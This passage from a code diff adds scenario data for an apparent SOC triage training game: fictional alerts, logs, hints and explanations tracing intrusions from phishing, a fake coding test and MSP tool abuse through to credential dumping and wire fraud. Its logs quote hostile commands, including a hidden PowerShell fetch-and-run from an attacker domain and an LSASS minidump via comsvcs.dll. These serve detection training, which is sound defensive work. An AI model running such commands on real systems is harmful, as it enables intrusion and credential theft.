+     explain:'Real attack. The sender domain is 3 days old, the attachment is macro-enabled and the sandbox timed out. Pivoting on WS-ACCT-14 shows j.ramirez opened it, then Word connected to 185.220.101.47. Isolating WS-ACCT-14 and blocking that IP here ends the attack before it starts.'},
+    {id:'n1c2',t:38,stage:'Execution',sev:'High',src:'EDR',title:'Office application spawned hidden, encoded PowerShell',
+     desc:'WINWORD.EXE launched powershell.exe with a hidden window and an encoded command. EDR decoded it to: IEX (New-Object Net.WebClient).DownloadString(\u2026)',
+     req:['host:WS-ACCT-14'],adds:['user:j.ramirez'],
+     ev:[[0,'Sysmon 1',R`host=WS-ACCT-14 user=HARBORLINE\j.ramirez parent=WINWORD.EXE image=powershell.exe cmd="powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA..."`,1],
+         [0.2,'Sysmon 3',R`host=WS-ACCT-14 image=powershell.exe dst=185.220.101.47:443`,1],
+         [1.5,'Sysmon 11',R`host=WS-ACCT-14 image=powershell.exe file=C:\Users\j.ramirez\AppData\Roaming\Microsoft\odupd.exe`]],
+     hint:'Office should never be the parent of a hidden PowerShell. Where is it connecting to?',
+     explain:'Real attack (T1059.001). A macro launched a PowerShell download cradle that talks to the same IP as the phishing stage. Isolate WS-ACCT-14. The attacker is running as j.ramirez, so disable that account as well.'},
+    {id:'n1c3',t:74,stage:'Persistence',sev:'Medium',src:'SIEM',title:'Scheduled task runs a binary from a user AppData folder',
+     desc:'A scheduled task was registered to run a binary from a user-writable profile path at every logon.',
+     req:['host:WS-ACCT-14'],adds:[],
+     ev:[[0,'Win 4698',R`host=WS-ACCT-14 subject=HARBORLINE\j.ramirez task=\OneDriveStandaloneUpdate_x64 action="C:\Users\j.ramirez\AppData\Roaming\Microsoft\odupd.exe" trigger=AtLogon`,1],
+         [0.8,'Sysmon 3',R`host=WS-ACCT-14 image=odupd.exe dst=185.220.101.47:443 interval=~60s`]],
+     hint:'Who dropped odupd.exe? Search for it.',
+     explain:'Real attack (T1053.005). odupd.exe was dropped by the PowerShell stage. The task is named to look like OneDrive, and it beacons every minute. The host needs isolating.'},
+    {id:'n1c4',t:118,stage:'Credential access (Kerberoasting)',sev:'High',src:'Identity',title:'Possible Kerberoasting: burst of RC4 service tickets',
+     desc:'One account requested service tickets for 9 SPNs in 40 seconds, all with RC4 encryption (0x17).',
+     req:['host:WS-ACCT-14','user:j.ramirez'],adds:['user:svc_sql'],
+     ev:[[0,'Win 4769',R`host=DC-01 account=j.ramirez@HARBORLINE.LOCAL service=svc_sql spn=MSSQLSvc/SQL-01.harborline.local:1433 enc=0x17 client=10.20.4.114`,1],
+         [0.2,'Win 4769',R`host=DC-01 account=j.ramirez@HARBORLINE.LOCAL service=svc_web spn=HTTP/intranet.harborline.local enc=0x17 client=10.20.4.114`,1],
+         [0.4,'Win 4769',R`host=DC-01 account=j.ramirez@HARBORLINE.LOCAL service=svc_reporting enc=0x17 client=10.20.4.114 (+6 more SPNs)`]],
+     hint:'Why would an AP clerk request a ticket for the SQL service account? Assume the weakest of those passwords is about to be cracked.',
+     explain:'Real attack (T1558.003). An accounts-payable clerk\u2019s workstation requested RC4 tickets for every SPN. svc_sql has a weak, old password, so assume it gets cracked offline. Disable or reset svc_sql as well as containing the workstation and user.'},
+    {id:'n1c5',t:162,stage:'Lateral movement',sev:'High',src:'SIEM',title:'Remote service install consistent with PsExec',
+     desc:'A service named PSEXESVC was installed on FS-02 right after a network logon. svc_sql normally only logs on to SQL-01.',
+     req:['user:svc_sql','host:WS-ACCT-14'],adds:['host:FS-02'],
+     ev:[[-0.3,'Win 4624',R`host=FS-02 type=3 account=HARBORLINE\svc_sql src=10.20.4.114 auth=NTLM`,1],
+         [0,'Win 7045',R`host=FS-02 service=PSEXESVC image=%SystemRoot%\PSEXESVC.exe account=LocalSystem`,1],
+         [0.3,'Sysmon 1',R`host=FS-02 parent=PSEXESVC.exe image=cmd.exe user=HARBORLINE\svc_sql`]],
+     hint:'Where does svc_sql normally log on? Pivot on it.',
+     explain:'Real attack (T1569.002). The cracked svc_sql credential was used from the clerk\u2019s machine to PsExec onto the finance file server. Contain FS-02 and svc_sql.'},
+    {id:'n1c6',t:205,stage:'Credential dumping',sev:'Critical',src:'EDR',title:'LSASS memory dump via comsvcs.dll MiniDump',
+     desc:'rundll32 opened LSASS with full access and wrote a minidump to disk.',
+     req:['host:FS-02'],adds:['user:adm.kowalski'],
+     ev:[[0,'Sysmon 1',R`host=FS-02 user=HARBORLINE\svc_sql image=rundll32.exe cmd="rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Windows\Temp\fs.dmp full"`,1],
+         [0.1,'Sysmon 10',R`host=FS-02 source=rundll32.exe target=lsass.exe access=0x1FFFFF`,1]],
+     hint:'Which privileged account left a session on FS-02 tonight?',
+     explain:'Real attack (T1003.001). adm.kowalski disconnected from an RDP session on FS-02 without logging off, so his domain admin credential was sitting in LSASS. Disable adm.kowalski and isolate FS-02 right away. This is the last stop before the domain.'},
+    {id:'n1c7',t:250,stage:'Domain compromise (DCSync)',sev:'Critical',src:'Identity',title:'DCSync: directory replication requested by a non-DC',fatal:true,
+     desc:'A non-domain-controller requested replication of all directory secrets.',
+     req:['host:FS-02','user:adm.kowalski'],adds:[],
+     ev:[[0,'Win 4662',R`host=DC-01 subject=HARBORLINE\adm.kowalski right=DS-Replication-Get-Changes-All src=10.20.2.15`,1]],
+     hint:'There\u2019s nothing left to triage here.',
+     explain:'DCSync (T1003.006). With domain admin credentials, the attacker pulled every password hash in the domain. Ransomware staging usually follows within hours.',
+     lose:'With adm.kowalski\u2019s credentials, the attacker replicated every password hash in HARBORLINE. By the morning stand-up, ransomware is staged on every server.'}
+   ]},
+  {name:'Side incident: account takeover', main:false,
+   steps:[
+    {id:'n1s1',t:292,stage:'MFA fatigue → takeover',sev:'Medium',src:'Identity',title:'MFA fatigue: 14 push denials, then an approval',
+     desc:'Repeated MFA push prompts were denied, then one was approved, all from the same foreign hosting IP.',
+     req:[],adds:['user:d.brooks','ip:45.153.160.2'],
+     ev:[[-6,'Entra ID',R`signin user=d.brooks result=MFA_denied ip=45.153.160.2 loc=Amsterdam,NL app=Office365 count=14`,1],
+         [0,'Entra ID',R`signin user=d.brooks result=success mfa=push_approved ip=45.153.160.2 loc=Amsterdam,NL`,1]],
+     hint:'Where does d.brooks normally sign in from?',
+     explain:'Real attack (T1621). After 14 denials, a tired user approved the push. Disable or reset d.brooks and block 45.153.160.2.'},
+    {id:'n1s2',t:318,stage:'Business email compromise',sev:'High',src:'Email',title:'Inbox rule forwards payment emails to an external address',
+     desc:'A new inbox rule silently forwards anything about invoices or payments to a personal webmail address.',
+     req:['user:d.brooks','ip:45.153.160.2'],adds:[],
+     ev:[[0,'M365',R`New-InboxRule user=d.brooks name="." forwardTo=dbrooks.harbor@proton.me conditions=subject contains "invoice","payment" ip=45.153.160.2`,1]],
+     hint:'Rules named "." are a classic hiding trick.',
+     explain:'Real attack: BEC setup. The attacker wants to see payment threads so they can redirect them. Contain d.brooks.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 2 --------------------------------- */
+{
+ id:'n2', num:2, name:'The Interview',
+ tag:'A developer took a "take-home coding test" from a recruiter. It took something home too.',
+ based:'The October 2026 Binance theft, which began with fake job interviews and a compromised engineer\u2019s laptop that reached a production service, and the poisoned LiteLLM release pushed through a compromised pipeline the same month.',
+ brief:'Harborline\u2019s engineering team runs HarborPay, the platform that pays thousands of carriers every night. Tonight you also cover the cloud and Kubernetes alerts. North Korea-linked crews have been posing as recruiters, and one of your developers has been job hunting.',
+ intel:[
+  'Threat actors are sending developers "take-home assessments" whose install scripts run malware.',
+  'Poisoned package releases are showing up in public registries, live for only a few hours.',
+  'On call tonight: r.vance (SRE). HarborPay payout batches run on schedule at 02:00 and 05:00 only.'
+ ],
+ ents:{
+  'host:DEV-LT-22':['Developer laptop · Payments team · k.osei · 10.40.1.22',60],
+  'host:CI-RUNNER-01':['Build runner · infrastructure pipelines (Terraform) · 10.40.8.11',120],
+  'host:CI-RUNNER-03':['Build runner · application builds · 10.40.8.13',120],
+  'host:DATA-WS-04':['Workstation · Data team · p.silva · 10.40.2.14',50],
+  'host:payout-worker':['Kubernetes pod · harborpay-prod/payouts · sends carrier payouts',400],
+  'host:invoice-api':['Kubernetes pod · harborpay-prod/invoicing',300],
+  'user:k.osei':['Kofi Osei · Backend engineer, Payments',40],
+  'user:g.adeyemi':['Grace Adeyemi · Platform engineer',40],
+  'user:r.vance':['Riley Vance · SRE, on call tonight',80],
+  'user:p.silva':['Paula Silva · Data analyst',40],
+  'user:f.ops.lee':['Jordan Lee · Finance Ops',40],
+  'key:AKIAHBK0SEI7':['Cloud access key · owner k.osei · scope: harborpay-prod (read + exec)',60],
+  'key:ci-deploy-token':['CI deploy token · pushes images to the prod registry',150],
+  'ip:91.208.197.14':['External · VPS hosting · Netherlands · no history',0],
+  'ip:45.86.230.17':['External · hosting · Moldova · no history',0],
+  'ip:102.89.34.5':['External · mobile ISP · Lagos, NG',40],
+  'domain:cdn-assess-portal.dev':['Domain registered 12 days ago',0]
+ },
+ alias:{'10.40.1.22':'host:DEV-LT-22','10.40.8.11':'host:CI-RUNNER-01','10.40.8.13':'host:CI-RUNNER-03','10.40.2.14':'host:DATA-WS-04'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2402 approved: Terraform PR #881, add read access for the analytics role. Applies via CI-RUNNER-01 tonight.`],
+  [1,'PagerDuty',R`On call tonight: r.vance (SRE). Secondary: g.adeyemi.`],
+  [1.5,'HR',R`HR-1180 remote work approved for g.adeyemi: Lagos, NG, Nov 10 – Dec 5. Compliant laptop + FIDO2 key issued.`],
+  [3,'Proxy',R`host=DEV-LT-22 user=k.osei GET https://www.linkedin.com/messaging/thread/2-MzU1... bytes_out=6KB`],
+  [6,'Proxy',R`host=DEV-LT-22 user=k.osei GET https://github.com/talent-assess-hq/fintech-takehome-v3/archive/main.zip bytes_in=1.9MB`],
+  [9,'Sysmon 1',R`host=DEV-LT-22 user=k.osei image=node.exe cmd="npm install" cwd=C:\Users\k.osei\Downloads\fintech-takehome-v3`],
+  [20,'Jira',R`DATA-311 in progress: p.silva building the Q4 carrier spend report from the hp-exports warehouse export.`],
+  [70,'Cloud',R`api=s3:GetObject actor=role/analytics src=DATA-WS-04 bucket=hp-exports objects=2,300`],
+  [158,'PagerDuty',R`INC-5521 triggered: invoice-api p99 latency > 2s. Acknowledged by r.vance.`],
+  [204,'HarborPay',R`change request FIN-772 (3 carrier bank updates) approved by f.ops.lee and controller m.ortega in the finance portal.`],
+  [180,'HarborPay',R`scheduled batch PB-0200 (carrier payouts, 2,114 recipients) submitted by scheduler, approvals=auto (schedule)`],
+ ],
+ noise:[
+  {id:'n2a',t:28,sev:'Medium',src:'Cloud',title:'IAM role policy modified at night',
+   desc:'An inline policy was added to a production IAM role outside business hours.',
+   ev:[[27,'CI',R`job=infra-terraform#881 host=CI-RUNNER-01 step="terraform apply" approved_by=g.adeyemi`],
+       [28,'Cloud',R`api=iam:PutRolePolicy role=analytics-read actor=role/terraform-ci src=CI-RUNNER-01`,1]],
+   hint:'Which runner made the change, and is there a ticket behind it?',
+   explain:'False positive. This is Terraform PR #881 (CHG-2402), applied by the infrastructure runner CI-RUNNER-01, approved and scheduled. Don\u2019t confuse it with CI-RUNNER-03.'},
+  {id:'n2b',t:66,sev:'Medium',src:'EDR',title:'Process read 2,300 files in 90 seconds',
+   desc:'Mass file access by a single process can mean staging before data theft.',
+   ev:[[66,'EDR',R`file_read host=DATA-WS-04 user=p.silva image=python.exe path=D:\exports\hp-exports\*.parquet count=2,300 window=90s`,1]],
+   hint:'What is p.silva working on tonight?',
+   explain:'False positive. This is p.silva\u2019s pandas job for the Q4 report (DATA-311), reading the export that the analytics role is allowed to pull.'},
+  {id:'n2c',t:104,sev:'High',src:'Identity',title:'Sign-in from a new country: g.adeyemi (Lagos, NG)',
+   desc:'First-ever sign-in for this user from Nigeria.',
+   ev:[[104,'Entra ID',R`signin user=g.adeyemi result=success ip=102.89.34.5 loc=Lagos,NG mfa=fido2 device=compliant`,1]],
+   hint:'Check HR records for g.adeyemi.',
+   explain:'False positive. Remote work is approved (HR-1180), and she signed in with a FIDO2 key on a compliant device. Compare that with a stolen key used from a VPS that has no history.'},
+  {id:'n2d',t:164,sev:'Medium',src:'Kubernetes',title:'kubectl exec into a production pod',
+   desc:'An interactive shell was opened inside a production container.',
+   ev:[[164,'K8s audit',R`verb=create resource=pods/exec ns=invoicing pod=invoice-api user=r.vance src=10.40.0.5 (corp VPN) cmd="/bin/sh"`,1]],
+   hint:'Who is on call, and is there an incident open?',
+   explain:'False positive. r.vance is the on-call SRE, working INC-5521 (invoice-api latency) from the corporate VPN. This is the baseline to compare the next exec against.'},
+  {id:'n2e',t:210,sev:'Medium',src:'HarborPay',title:'Carrier bank details changed (3 carriers)',
+   desc:'Bank account details were updated for three carriers.',
+   ev:[[210,'HarborPay',R`audit action=update_bank_details count=3 actor=f.ops.lee via=finance-portal approvals=2 ref=FIN-772`,1]],
+   hint:'How many approvals, and through which channel?',
+   explain:'False positive. This went through the finance portal with dual approval (FIN-772), which is how bank changes are supposed to happen.'}
+ ],
+ chains:[
+  {name:'Main intrusion: fake interview → payouts', main:true, delay:{ent:'ip:91.208.197.14',mins:45},
+   steps:[
+    {id:'n2c1',t:14,stage:'Initial access (fake job interview)',sev:'Medium',src:'EDR',title:'npm install spawned hidden PowerShell',
+     desc:'A postinstall script in a project from the Downloads folder launched PowerShell with a hidden window and a download cradle.',
+     req:[],adds:['host:DEV-LT-22','ip:91.208.197.14'],
+     ev:[[0,'Sysmon 1',R`host=DEV-LT-22 user=k.osei parent=node.exe image=powershell.exe cmd="powershell -w hidden -c iwr https://cdn-assess-portal.dev/u.ps1 | iex"`,1],
+         [0.4,'Sysmon 3',R`host=DEV-LT-22 image=powershell.exe dst=91.208.197.14:443 sni=cdn-assess-portal.dev`,1],
+         [1.2,'Sysmon 11',R`host=DEV-LT-22 image=powershell.exe file=C:\Users\k.osei\AppData\Local\nodehelper\nodehelper.exe`]],
+     hint:'Where did this project come from? Look at k.osei\u2019s activity a few minutes before the alert.',
+     explain:'Real attack. k.osei downloaded a "take-home coding test" from a LinkedIn recruiter, and its install script pulled a payload from a 12-day-old domain. That\u2019s the fake-interview playbook. Isolating DEV-LT-22 and blocking 91.208.197.14 here keeps the night quiet.'},
+    {id:'n2c2',t:44,stage:'Credential theft',sev:'High',src:'EDR',title:'Unknown process read cloud and Kubernetes credentials',
+     desc:'An unsigned binary read the AWS credentials file, the kubeconfig and the browser cookie store, then sent 48 KB out.',
+     req:['host:DEV-LT-22'],adds:['key:AKIAHBK0SEI7','user:k.osei'],
+     ev:[[0,'Sysmon 1',R`host=DEV-LT-22 user=k.osei parent=powershell.exe image=nodehelper.exe signed=false`,1],
+         [0.2,'EDR',R`file_read host=DEV-LT-22 image=nodehelper.exe files=".aws\credentials (key_id=AKIAHBK0SEI7)", ".kube\config (harborpay-prod)", "Chrome\Default\Cookies"`,1],
+         [0.6,'Sysmon 3',R`host=DEV-LT-22 image=nodehelper.exe dst=91.208.197.14:443 bytes_out=48KB`]],
+     hint:'Assume everything that file held is now in the attacker\u2019s hands. What credentials can you revoke?',
+     explain:'Real attack. The dropper stole k.osei\u2019s cloud key AKIAHBK0SEI7, his kubeconfig and his session cookies. Revoke the key and disable k.osei, not just the laptop. Stolen credentials work from anywhere.'},
+    {id:'n2c3',t:92,stage:'Cloud reconnaissance',sev:'High',src:'Cloud',title:'Developer access key used from an unfamiliar hosting IP',
+     desc:'A developer\u2019s key made API calls from a VPS with no history at Harborline.',
+     req:['key:AKIAHBK0SEI7'],adds:[],
+     ev:[[0,'Cloud',R`api=sts:GetCallerIdentity key=AKIAHBK0SEI7 src=91.208.197.14 ua=aws-cli/2.17`,1],
+         [0.3,'Cloud',R`api=eks:DescribeCluster cluster=harborpay-prod key=AKIAHBK0SEI7 src=91.208.197.14`,1],
+         [1,'Cloud',R`api=secretsmanager:ListSecrets key=AKIAHBK0SEI7 src=91.208.197.14 result=AccessDenied`]],
+     hint:'Isolating the laptop doesn\u2019t stop a stolen key.',
+     explain:'Real attack. The attacker checked whose key it is, then went straight for the production cluster. Revoke AKIAHBK0SEI7 now.'},
+    {id:'n2c4',t:140,stage:'Production access',sev:'High',src:'Kubernetes',title:'kubectl exec into the production payouts pod',
+     desc:'An interactive shell was opened in the payouts service, which moves money.',
+     req:['key:AKIAHBK0SEI7'],adds:['host:payout-worker'],
+     ev:[[0,'K8s audit',R`verb=create resource=pods/exec ns=payouts pod=payout-worker user=k.osei src=91.208.197.14 cmd="/bin/sh"`,1],
+         [2,'K8s audit',R`pod=payout-worker exec cmd="env | grep -i PAYOUT; curl -s http://payout-api.internal/v1/carriers?limit=50" user=k.osei`]],
+     hint:'Compare this with r.vance\u2019s exec into invoice-api. Revoking a key doesn\u2019t close a shell that\u2019s already open.',
+     explain:'Real attack. k.osei isn\u2019t on call, isn\u2019t on the VPN and is presumably asleep. This is his stolen identity, coming from 91.208.197.14. Revoke the key and also isolate payout-worker to kill the live shell.'},
+    {id:'n2c5',t:188,stage:'Fraud setup',sev:'Critical',src:'HarborPay',title:'Carrier bank details changed by the payout service itself',
+     desc:'Fourteen carriers\u2019 bank details were changed through the internal API with no approvals.',
+     req:['host:payout-worker'],adds:[],
+     ev:[[0,'HarborPay',R`audit action=update_bank_details count=14 actor=svc-payout source=payout-worker via=internal-api approvals=none`,1],
+         [0.5,'HarborPay',R`new_bank=Revolut-LT iban=LT62 3250 0xxx… (14 carriers, all top-50 by volume)`]],
+     hint:'How are bank changes supposed to happen? See FIN-772.',
+     explain:'Real attack. Real changes go through the finance portal with two approvals. This one came from inside the payout pod with none. Isolate payout-worker before the next batch.'},
+    {id:'n2c6',t:236,stage:'Theft',sev:'Critical',src:'HarborPay',title:'Off-schedule payout batch submitted: $4.1M',fatal:true,
+     desc:'An unscheduled payout batch to the 14 modified carriers was submitted.',
+     req:['host:payout-worker'],adds:[],
+     ev:[[0,'HarborPay',R`batch=PB-X-1121 submitted_by=svc-payout source=payout-worker amount=$4,112,880 recipients=14 schedule=none`,1]],
+     hint:'Too late.',
+     explain:'The payout went out. One engineer\u2019s laptop led all the way to production money movement.',
+     lose:'$4.1M went to attacker-controlled accounts in fourteen payouts. One "coding test" on one laptop led straight to production money movement, the same shape as this fall\u2019s record exchange heist.'}
+   ]},
+  {name:'Side incident: poisoned package in CI', main:false,
+   steps:[
+    {id:'n2s1',t:116,stage:'Supply chain compromise',sev:'Medium',src:'EDR',title:'Build dependency made an outbound connection during install',
+     desc:'A Python package installed during an application build connected to an unknown host.',
+     req:[],adds:['host:CI-RUNNER-03','key:ci-deploy-token'],
+     ev:[[0,'CI',R`job=harborpay-web#4471 host=CI-RUNNER-03 step="pip install -r requirements.txt" resolved=fastsqlx==2.4.1 (published 3h ago)`,1],
+         [0.3,'Sysmon 3',R`host=CI-RUNNER-03 image=python3 dst=45.86.230.17:443 bytes_out=22KB`,1],
+         [0.6,'CI',R`job=harborpay-web#4471 env contains ci-deploy-token (masked)`]],
+     hint:'What was in the job\u2019s environment when that package ran?',
+     explain:'Real attack: a poisoned release. fastsqlx 2.4.1 was three hours old and phoned home during the build. The job environment held ci-deploy-token, so isolate the runner and revoke the token.'},
+    {id:'n2s2',t:178,stage:'Registry tampering',sev:'High',src:'Cloud',title:'CI deploy token used from outside CI',
+     desc:'The deploy token pushed an image from an IP that isn\u2019t a build runner.',
+     req:['key:ci-deploy-token'],adds:[],
+     ev:[[0,'Registry',R`push image=harborpay-web:latest token=ci-deploy-token src=45.86.230.17`,1]],
+     hint:'Tokens don\u2019t care where they\u2019re used from.',
+     explain:'Real attack. A tampered image was pushed to the production registry with the stolen token. Revoke ci-deploy-token and block 45.86.230.17.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 3 --------------------------------- */
+{
+ id:'n3', num:3, name:'Remote Hands',
+ tag:'Your MSP has the keys to everything. Tonight, so does someone else.',
+ based:'The ConnectWise ScreenConnect partner-account abuse disclosed Nov 11, 2026, where third-party extensions were the suspected route in, and the Crédit Mutuel Arkéa fraudulent transfers that came through a service provider\u2019s platform.',
+ brief:'Harborline\u2019s IT is co-managed by Brightline IT, an MSP that reaches into your machines with the LinkDesk remote-access platform. Treasury releases wires overnight. Threat intel says attackers are getting into remote-access platforms through their add-ons.',
+ intel:[
+  'Remote-access platform partners are being hit through third-party extensions rather than through the product itself.',
+  'Brightline\u2019s contract: remote sessions need an open Harborline ticket, weekdays 07:00–19:00 or emergency tickets only.',
+  'Treasury rule: a payee must be created and approved by two different people on two different workstations.'
+ ],
+ ents:{
+  'host:WS-FIN-02':['Workstation · Treasury · used by c.mendes · 10.20.6.12',80],
+  'host:WS-TRES-01':['Workstation · Treasury manager · a.lund · 10.20.6.30',80],
+  'host:WS-RECV-01':['Workstation · Receiving dock office · 10.20.7.31',40],
+  'host:WS-SALES-09':['Workstation · Sales · 10.20.5.49',40],
+  'host:FS-02':['File server · finance shares · 10.20.2.15',150],
+  'host:PRN-3F':['Printer · 3rd floor · 10.20.9.40',10],
+  'user:c.mendes':['Carla Mendes · Treasury analyst (payment initiator)',60],
+  'user:a.lund':['Anders Lund · Treasury manager (payment approver)',60],
+  'user:jcarver':['Brightline IT technician account',30],
+  'user:m.ibarra':['Brightline IT technician account',30],
+  'user:t.nguyen':['Tran Nguyen · IT Helpdesk',40],
+  'vendor:LinkDesk':['Brightline IT remote-access platform (MSP) · extension ToolboxPlus 3.2 enabled · suspending cuts off all MSP support',120],
+  'vendor:SupportBeam':['Third-party remote-access app · not approved at Harborline',0],
+  'ip:193.32.162.80':['External · VPS · no history',0]
+ },
+ alias:{'10.20.6.12':'host:WS-FIN-02','10.20.6.30':'host:WS-TRES-01','10.20.7.31':'host:WS-RECV-01','10.20.5.49':'host:WS-SALES-09','10.20.2.15':'host:FS-02','10.20.9.40':'host:PRN-3F'},
+ bg:[
+  [0.2,'Win 4800',R`host=WS-FIN-02 account=HARBORLINE\c.mendes event="workstation locked" (left powered on overnight)`],
+  [0.6,'ITSM',R`MSP-SOW reminder: Brightline remote sessions need an open Harborline ticket. Window: weekdays 07:00–19:00 or emergency tickets.`],
+  [1,'ITSM',R`MSP-4410 opened (emergency): receiving dock label printer down on WS-RECV-01. Assigned to Brightline (m.ibarra).`],
+  [1.5,'ITSM',R`REQ-8830 closed: a.lund lost his phone. MFA methods reset after a verified callback to his manager. Performed by t.nguyen at 22:40.`],
+  [2,'TreasuryNet',R`policy: payee creation and approval require two different users on two different workstations.`],
+  [3,'ITSM',R`PRB-112 known issue: PRN-3F firmware tries to reach a retired scan-to-cloud endpoint over SMB. Blocked by policy. Vendor fix pending.`],
+  [4,'TreasuryNet',R`scheduled release 01:00: PAY-99120 to Nordfuel AG.`],
+  [18,'SCCM',R`deployment="Adobe Reader 25.004 update" target=Sales collection status=running`],
+  [60,'Win 4624',R`host=WS-TRES-01 type=7 (unlock) account=HARBORLINE\a.lund note="no further activity"`]
+ ],
+ noise:[
+  {id:'n3a',t:26,sev:'Medium',src:'LinkDesk',title:'Remote session started at night',
+   desc:'A Brightline technician opened a remote session after hours.',
+   ev:[[26,'LinkDesk',R`session_start host=WS-RECV-01 tech=m.ibarra ticket=MSP-4410 mode=attended (on-site user accepted)`,1],
+       [31,'LinkDesk',R`session host=WS-RECV-01 tech=m.ibarra action=install_driver "Zebra ZD621" result=ok`]],
+   hint:'Ticket, mode, host. Compare all three with the other LinkDesk session tonight.',
+   explain:'False positive. It\u2019s an emergency ticket (MSP-4410), attended, on the right machine, fixing the right thing. This is what a legitimate MSP session looks like.'},
+  {id:'n3b',t:58,sev:'Medium',src:'EDR',title:'Silent MSI install',
+   desc:'Software was installed silently with msiexec /qn.',
+   ev:[[58,'Sysmon 1',R`host=WS-SALES-09 parent=CcmExec.exe image=msiexec.exe cmd="msiexec /i AcroRdr25004.msi /qn" signer="Adobe Inc." (valid)`,1]],
+   hint:'What\u2019s the parent process?',
+   explain:'False positive. SCCM is deploying a signed Adobe update. The silent flag is normal for software deployment.'},
+  {id:'n3c',t:84,sev:'High',src:'Identity',title:'MFA methods reset for a treasury user',
+   desc:'All MFA methods were removed and re-registered for a privileged finance user.',
+   ev:[[84,'Entra ID',R`audit action="reset MFA methods" target=a.lund by=t.nguyen ref=REQ-8830 verification=manager_callback`,1]],
+   hint:'It\u2019s a treasury approver. That\u2019s scary, but is it ticketed and verified?',
+   explain:'False positive, and a tricky one. It touches a.lund, but it was ticketed (REQ-8830), verified by a callback and done before anything else happened. The attacker didn\u2019t need a.lund\u2019s MFA, because his password was saved in a browser.'},
+  {id:'n3d',t:176,sev:'Medium',src:'TreasuryNet',title:'Large payment release: €410,000',
+   desc:'A six-figure payment is being released overnight.',
+   ev:[[176,'TreasuryNet',R`payment PAY-99120 amount=€410,000 payee="Nordfuel AG" (payee since 2019) created_by=c.mendes src=10.20.6.12 at 18:12, approved_by=a.lund src=10.20.6.30 at 18:40, release=scheduled`,1]],
+   hint:'When was it created and approved, and from how many machines?',
+   explain:'False positive. A long-standing supplier, created and approved during business hours from two machines, released on schedule. This is dual control working.'},
+  {id:'n3e',t:240,sev:'Low',src:'Firewall',title:'Outbound SMB to the internet blocked',
+   desc:'A device repeatedly tried to reach an internet host on port 445.',
+   ev:[[240,'Firewall',R`host=PRN-3F dst=52.0.14.9:445 action=deny count=212`,1]],
+   hint:'Search the problem tickets.',
+   explain:'False positive. A known printer firmware bug (PRB-112), already blocked.'},
+  {id:'n3f',t:296,sev:'Low',src:'Identity',title:'Vendor account password expiring',
+   desc:'Informational: a vendor account\u2019s password expires in three days.',
+   ev:[[296,'Entra ID',R`notice user=m.ibarra password_expires_in=3d`,1]],
+   hint:'Informational.',
+   explain:'False positive. It\u2019s a housekeeping notice.'}
+ ],
+ chains:[
+  {name:'Main intrusion: MSP tool → wire fraud', main:true,
+   steps:[
+    {id:'n3c1',t:10,stage:'Initial access (MSP remote tool)',sev:'Low',src:'LinkDesk',title:'Remote session started outside the MSP window',
+     desc:'A Brightline technician account opened an unattended LinkDesk session on a treasury workstation at 23:10. No ticket is referenced.',
+     req:[],adds:['vendor:LinkDesk','host:WS-FIN-02','ip:193.32.162.80'],
+     ev:[[0,'LinkDesk',R`session_start host=WS-FIN-02 tech=jcarver ticket=none mode=unattended ext=ToolboxPlus 3.2 relay=193.32.162.80`,1],
+         [1,'LinkDesk',R`ext=ToolboxPlus action=run_command host=WS-FIN-02 cmd="whoami /all & net group \"Treasury\" /domain"`]],
+     hint:'Compare this with the other LinkDesk session tonight. Which one has a ticket, and what ran the first command?',
+     explain:'Real attack. There\u2019s no ticket, it\u2019s outside the window, it\u2019s unattended on a treasury PC, and the first action is reconnaissance through the ToolboxPlus extension. It matches this month\u2019s partner-extension abuse. Suspend LinkDesk and isolate WS-FIN-02.'},
+    {id:'n3c2',t:42,stage:'Persistence (second remote tool)',sev:'Medium',src:'EDR',title:'Unapproved remote-access app installed silently',
+     desc:'A second remote-access tool was installed through the MSP agent and set for unattended access.',
+     req:['vendor:LinkDesk'],adds:['vendor:SupportBeam'],
+     ev:[[0,'Sysmon 1',R`host=WS-FIN-02 parent=LinkDesk.ClientService.exe image=msiexec.exe cmd="msiexec /i C:\Windows\Temp\sb.msi /qn"`,1],
+         [1,'Sysmon 1',R`host=WS-FIN-02 image=SupportBeam.exe user=SYSTEM args="--silent --unattended-password ****"`,1],
+         [1.6,'Sysmon 3',R`host=WS-FIN-02 image=SupportBeam.exe dst=193.32.162.80:443`]],
+     hint:'If you suspend LinkDesk now, does the attacker still have a way in?',
+     explain:'Real attack. Attackers install a backup remote tool so that losing the first one doesn\u2019t lock them out. Once SupportBeam is in, suspending LinkDesk isn\u2019t enough, so isolate the host.'},
+    {id:'n3c3',t:100,stage:'Account abuse',sev:'High',src:'Identity',title:'Initiator and approver signed in from the same workstation',
+     desc:'Both treasury roles authenticated to TreasuryNet from one machine within three minutes.',
+     req:['host:WS-FIN-02',['vendor:LinkDesk','vendor:SupportBeam']],adds:['user:c.mendes','user:a.lund'],
+     ev:[[0,'TreasuryNet',R`login user=c.mendes src=10.20.6.12 method=saved_browser_password+device_cert`,1],
+         [2.5,'TreasuryNet',R`login user=a.lund src=10.20.6.12 method=saved_browser_password mfa=remembered_device`,1]],
+     hint:'c.mendes\u2019s screen has been locked since 22:51. Who is typing?',
+     explain:'Real attack. Dual control means two people on two machines. Both identities signed in from WS-FIN-02 while its owner was asleep, using passwords saved in the browser, with the attacker driving through the remote tools. Disable both accounts and isolate the host.'},
+    {id:'n3c4',t:150,stage:'Fraud setup',sev:'High',src:'TreasuryNet',title:'New payee created and approved within four minutes',
+     desc:'A new foreign payee was created and approved, both from the same workstation.',
+     req:['host:WS-FIN-02','user:c.mendes'],adds:[],
+     ev:[[0,'TreasuryNet',R`payee_create name="Marlin Freight Services GmbH" iban=DE44 5001 0517 5407 3249 31 by=c.mendes src=10.20.6.12`,1],
+         [3.5,'TreasuryNet',R`payee_approve name="Marlin Freight Services GmbH" by=a.lund src=10.20.6.12`,1]],
+     hint:'Check the treasury policy in the logs.',
+     explain:'Real attack. It breaks the two-workstation rule, it\u2019s a brand-new beneficiary and it happened at 01:30. The wire comes next. Disable a.lund now if you haven\u2019t.'},
+    {id:'n3c5',t:205,stage:'Theft (wire released)',sev:'Critical',src:'TreasuryNet',title:'Wire released: €2.8M to a new payee',fatal:true,
+     desc:'A wire to the new payee was approved and released immediately.',
+     req:['host:WS-FIN-02','user:a.lund'],adds:[],
